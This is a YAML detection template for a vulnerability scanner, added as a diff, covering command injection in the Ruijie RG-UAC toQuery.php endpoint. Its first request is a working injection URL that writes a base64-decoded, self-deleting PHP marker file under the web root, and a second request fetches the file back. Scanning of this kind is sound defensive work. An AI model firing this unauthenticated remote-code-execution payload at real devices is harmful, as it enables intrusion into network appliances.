@@ -1,0 +1,79 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv-rguac-toquery-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/view/Behavior/toQuery.php?method=getList&objClass=objClass%3D1%7Cecho+PD9waHAgZWNobyAidHM3ZjNhOWMyZThiMWQ0cDYiO0B1bmxpbmsoX19GSUxFX18pOz8%2B+%7C+base64+-d+%3E+%2Fvar%2Fwww%2Freporter%2Fview%2FBehavior%2Ftsconv9daa.php+%7C+grep'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: objClass 参数管道注入，解码写入自删除 PHP 到 view/Behavior 目录
+    ExecuteCondition: ''
+  - Method: GET
+    Url: /view/Behavior/tsconv9daa.php
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 回取写入文件，验证标记回显（文件已被 unlink 清理）
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: '9.8'
+Fingerprint: Ruijie
+Lang:
+  - php
+Tags:
+  - rce
+  - command-injection
+  - network-device
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 锐捷 RG-UAC toQuery.php 命令注入写文件（取回验证）
+    Description: |
+      锐捷 RG-UAC 统一上网行为管理与审计系统 /view/Behavior/toQuery.php 的 objClass 参数
+      未过滤拼入 shell 管道，可注入任意命令（同型漏洞此前已覆盖 online.php 等端点，
+      本模板是 toQuery.php 这一独立端点的补充覆盖）。
+      判定依据（**两步取回验证**）：注入 echo <base64> | base64 -d > 写入一个只回显探测
+      标记 ts7f3a9c2e8b1d4p6 并自删除的 PHP；第 2 步 GET /view/Behavior/tsconv9daa.php，
+      只有响应包含标记才判定——命令真的执行、文件真的落盘且被解析，误报率低。
+      已知边界：写入 PHP echo 后 unlink 自删除，不在目标留可利用文件；Web 根路径与
+      实际部署不一致时漏报（非误报）。
+    Solution: |
+      objClass 参数做白名单校验；升级锐捷官方修复版本；Web 根目录禁用上传/写入。
+  en:
+    Name: Ruijie RG-UAC toQuery.php Command Injection File Write (Fetch-back Verify)
+    Description: |
+      The objClass parameter of Ruijie RG-UAC /view/Behavior/toQuery.php is concatenated
+      into a shell pipeline unfiltered, allowing arbitrary command injection (sibling
+      endpoints online.php etc. are already covered; this template adds the distinct
+      toQuery.php endpoint).
+      Detection (two-step fetch-back): injects echo <base64> | base64 -d > to drop a PHP
+      file that only echoes the probe marker ts7f3a9c2e8b1d4p6 and deletes itself; step 2
+      GETs /view/Behavior/tsconv9daa.php — a hit requires the marker in the response
+      (command executed, file dropped and parsed), keeping false positives low.
+      Known limits: the PHP unlinks itself after echoing, leaving no exploitable file; a
+      mismatched web root causes a miss (false negative).
+    Solution: |
+      Whitelist-validate objClass; upgrade to the Ruijie patched version; forbid
+      write/upload under the web root.
